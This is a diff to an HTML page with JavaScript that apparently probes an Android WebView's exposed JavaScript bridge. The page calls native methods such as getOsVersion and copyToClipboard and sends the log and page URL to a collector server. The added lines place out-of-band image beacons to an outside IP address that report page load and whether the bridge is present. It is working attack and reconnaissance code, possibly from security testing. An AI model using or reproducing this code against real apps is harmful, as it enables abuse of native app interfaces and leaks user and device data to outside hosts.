@@ -7,7 +7,7 @@ var out=[];
 function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
 function P(tag){
   var body=JSON.stringify({mark:MARK,tag:tag,href:location.href.slice(0,160),log:out.join(' | ')});
-  try{fetch('http://127.0.0.1:18081/r',{method:'POST',body:body}).then(function(r){L('post='+tag+':'+r.status);}).catch(function(e){L('postERR='+tag+':'+e);});}catch(e){L('postEXC='+tag+':'+e);}
+  try{fetch('http://10.0.2.2:18081/r',{method:'POST',body:body}).then(function(r){L('post='+tag+':'+r.status);}).catch(function(e){L('postERR='+tag+':'+e);});}catch(e){L('postEXC='+tag+':'+e);}
 }
 window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
 L('href='+location.href.slice(0,80));
@@ -19,6 +19,7 @@ if(A){
   try{L('os='+A.getOsVersion());}catch(e){L('osERR='+e);}
   try{A.copyToClipboard(MARK);L('clip=ok');}catch(e){L('clipERR='+e);}
 }else{L('bridge-absent');}
+new Image().src='http://43.142.188.143:18080/api/oob/c/3c9b8c3cbeaf979e124a80d51b33d020/loaded-'+NONCE+'.png';
 P('t1');
-setTimeout(function(){P('t2');},5000);
+setTimeout(function(){P('t2');new Image().src='http://43.142.188.143:18080/api/oob/c/3c9b8c3cbeaf979e124a80d51b33d020/bridge-'+NONCE+'-'+(A?'yes':'no')+'.png';},5000);
 </script></body></html>
